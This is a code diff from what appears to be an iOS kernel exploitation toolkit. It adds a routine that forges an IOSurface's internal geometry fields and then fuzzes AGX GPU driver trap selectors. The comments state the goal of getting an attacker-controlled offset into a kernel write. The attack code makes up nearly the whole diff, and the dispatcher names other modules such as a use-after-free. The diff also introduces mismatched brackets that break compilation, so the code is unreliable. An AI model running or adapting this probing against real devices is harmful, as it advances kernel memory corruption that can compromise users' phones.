@@ -11176,8 +11176,185 @@ NSString *ModIOSRtoAGX(void) {
     return out;
 }
 
+// ---- with the surface ID selecting the sub-operation, sweep the rest ---------
+// The iosurface->AGX bridge found something no sweep had produced: handing AGX
+// sel=4 the IOSurface ID in arg2 returns the SAME driver-specific status 0xe that
+// arg=2 returns.  So the argument this selector reads is a surface handle, and a
+// real surface selects the same sub-operation as the magic value 2.
+//
+// That matters because the surface's geometry is ours to set.  The bridge
+// corrupted a 64x64 surface to w=65536 h=65536 bpr=262144 and the IOSurface API
+// reported exactly those values, so the kernel reads dimensions from a struct in
+// our heap.  A driver that computes an offset from width or bytesPerRow will
+// compute it from our number.
+//
+// The size parameter is capped at 256, so the length of any write is bounded -
+// but the OFFSET need not be, and the offset is what a corrupted width produces.
+// This holds the surface ID fixed in the position that selects the
+// sub-operation and sweeps every other argument across a wide range, looking for
+// one whose answer tracks it.
+NSString *ModIOSRParams(void) {
+    NSMutableString *out = [NSMutableString string];
+    NSArray *paths = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
+                                                         NSUserDomainMask, YES);
+    NSString *logf = [[paths firstObject]
+                      stringByAppendingPathComponent:@"iosr_params.txt"];
+    NSMutableString *buf = [NSMutableString string];
+
+    // ---- a surface with geometry we control ----
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(64), (id)kIOSurfaceHeight: @(64),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @(0x42475241)};
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) { [out appendString:@"IOSurfaceCreate failed\n"]; return out; }
+    uint64_t obj = (uint64_t)surf;
+    uint64_t inner = *(uint64_t *)(obj + 0x08);
+    if (inner < 0x100000000ULL || inner > 0x7f0000000000ULL) {
+        [out appendFormat:@"bad inner pointer %#llx\n",
+         (unsigned long long)inner];
+        CFRelease(surf); return out;
+    }
+    uint64_t *t = (uint64_t *)inner;
+    if (t[0x28 / 8] != 0x4d55545aULL || t[0x60 / 8] != 0x4d55545a4d55545aULL) {
+        [out appendString:@"magic mismatch\n"]; CFRelease(surf); return out;
+    }
+    uint32_t surfID = IOSurfaceGetID(surf);
+
+    // the geometry values to try: real, mildly corrupted, and far corrupted
+    struct { uint64_t w, h, bpr, alloc; const char *tag; } geos[] = {
+        {64, 64, 256, 16384, "real"},
+        {256, 256, 1024, 262144, "mild"},
+        {4096, 4096, 16384, 16777216, "far"},
+        {65536, 65536, 262144, 1073741824, "extreme"},
+    };
+    const int NG = 4;
+
+    typedef kern_return_t (*Trap2Fn)(io_connect_t, uint32_t, uintptr_t, uintptr_t);
+    typedef kern_return_t (*TrapN)(io_connect_t, uint32_t, uintptr_t, uintptr_t,
+                                   uintptr_t, uintptr_t, uintptr_t, uintptr_t);
+    Trap2Fn t2 = (Trap2Fn)dlsym(RTLD_DEFAULT, "IOConnectTrap2");
+    TrapN t4 = (TrapN)dlsym(RTLD_DEFAULT, "IOConnectTrap4");
+    TrapN t6 = (TrapN)dlsym(RTLD_DEFAULT, "IOConnectTrap6");
+    if (!t2 || !t4 || !t6) { [out appendString:@"trap ABSENT\n"]; CFRelease(surf); return out; }
+
+    io_connect_t c = 0;
+    int r = openUserClient("AGXAcceleratorG13P_B0", 1, &c);
+    if (r != 0 || !c) {
+        [out appendFormat:@"AGX not openable (kr=%#x)\n", r];
+        CFRelease(surf); return out;
+    }
+
+    // values to sweep: small, the size range, and far beyond it
+    const uint64_t vals[] = {
+        0, 1, 2, 3, 4, 8, 16, 32, 64, 128, 255, 256, 257, 512, 1024, 4096,
+        16384, 65536, 262144, 0x1000000, 0x7fffffff, 0x80000000,
+        0xffffffffffffffffULL
+    };
+    const int NV = (int)(sizeof vals / sizeof vals[0]);
+
+    int changed = 0, calls = 0;
+    const uint32_t sels[] = {4, 5, 6};
+    const int NS = 3;
+
+    for (int g = 0; g < NG; g++) {
+        // set the geometry
+        t[0x98 / 8] = geos[g].w;
+        t[0xa0 / 8] = geos[g].h;
+        t[0xa8 / 8] = geos[g].bpr;
+        t[0x90 / 8] = geos[g].alloc;
+        [buf appendFormat:@"\n==== geometry %s: w=%llu h=%llu bpr=%llu "
+                    @"alloc=%llu (API: w=%lu bpr=%zu) ====\n",
+         geos[g].tag, (unsigned long long)geos[g].w,
+         (unsigned long long)geos[g].h, (unsigned long long)geos[g].bpr,
+         (unsigned long long)geos[g].alloc,
+         (unsigned long)IOSurfaceGetWidth(surf),
+         IOSurfaceGetBytesPerRow(surf)];
+
+        for (int si = 0; si < NS; si++) {
+            uint32_t sel = sels[si];
+            // arity 2: arg2 = surfID (the sub-operation), arg1 swept
+            {
+                kern_return_t prev = 0;
+                int first = 1;
+                for (int vi = 0; vi < NV; vi++) {
+                    kern_return_t kr = t2(c, sel, (uintptr_t)vals[vi],
+                                          (uintptr_t)surfID);
+                    calls++;
+                    if (first) { prev = kr; first = 0; }
+                    else if (kr != prev) {
+                        changed++;
+                        [buf appendFormat:@"  %s sel=%u t2 arg1=%llu arg2=surfID "
+                                    @"-> %#x (was %#x)\n", geos[g].tag, sel,
+                         (unsigned long long)vals[vi], kr, prev];
+                        prev = kr;
+                    }
+                }
+            }
+            // arity 4: arg0 = surfID, arg1 and arg2 and arg3 swept in turn
+            for (int ai = 1; ai <= 3; ai++) {
+                kern_return_t prev = 0;
+                int first = 1;
+                for (int vi = 0; vi < NV; vi++) {
+                    uintptr_t a[6] = {0, 0, 0, 0, 0, 0};
+                    a[0] = (uintptr_t)surfID;
+                    a[ai] = (uintptr_t)vals[vi];
+                    kern_return_t kr = t4(c, sel, a[0], a[1], a[2], a[3],
+                                          a[4], a[5]);
+                    calls++;
+                    if (first) { prev = kr; first = 0; }
+                    else if (kr != prev) {
+                        changed++;
+                        [buf appendFormat:@"  %s sel=%u t4 arg%d=%llu arg0=surfID "
+                                    @"-> %#x (was %#x)\n", geos[g].tag, sel, ai,
+                         (unsigned long long)vals[vi], kr, prev];
+                        prev = kr;
+                    }
+                }
+            }
+            // arity 6: arg0 = surfID, arg1..arg5 swept in turn
+            for (int ai = 1; ai <= 5; ai++) {
+                kern_return_t prev = 0;
+                int first = 1;
+                for (int vi = 0; vi < NV; vi++) {
+                    uintptr_t a[6] = {0, 0, 0, 0, 0, 0};
+                    a[0] = (uintptr_t)surfID;
+                    a[ai] = (uintptr_t)vals[vi];
+                    kern_return_t kr = t6(c, sel, a[0], a[1], a[2], a[3],
+                                          a[4], a[5]);
+                    calls++;
+                    if (first) { prev = kr; first = 0; }
+                    else if (kr != prev) {
+                        changed++;
+                        [buf appendFormat:@"  %s sel=%u t6 arg%d=%llu arg0=surfID "
+                                    @"-> %#x (was %#x)\n", geos[g].tag, sel, ai,
+                         (unsigned long long)vals[vi], kr, prev];
+                        prev = kr;
+                    }
+                }
+            }
+        }
+    }
+
+    // restore the real geometry, so nothing is left corrupted
+    t[0x98 / 8] = 64; t[0xa0 / 8] = 64; t[0xa8 / 8] = 256; t[0x90 / 8] = 16384;
+    IOServiceClose(c);
+    CFRelease(surf);
+
+    [buf appendFormat:@"\ntotal: %d calls, %d code changes\n", calls, changed];
+    [buf writeToFile:logf atomically:YES encoding:NSUTF8StringEncoding error:nil];
+    [out appendFormat:@"iosr params done: %d calls, %d changed, written to %@\n",
+     calls, changed, logf];
+    for (NSString *line in [buf componentsSeparatedByString:@"\n"]) {
+        if ([line hasPrefix:@"  "] || [line hasPrefix:@"====")
+            || [line hasPrefix:@"total:"])
+            [out appendFormat:@"%@\n", line];
+    }
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
-    CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
+    CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager"];
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
     if (!d) {
         m = IOServiceMatching("IOTimeSyncFamily");
@@ -11299,6 +11476,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"trap all"])           return ModTrapAll();
     if ([name hasPrefix:@"iosr trap"])          return ModIOSRTrap();
     if ([name hasPrefix:@"iosurface to agx"])  return ModIOSRtoAGX();
+    if ([name hasPrefix:@"iosr params"])        return ModIOSRParams();
 
     if ([name hasPrefix:@"async table"])       return ModAsyncTable();
     if ([name hasPrefix:@"igmp uaf"])          return ModIGMPUAF();
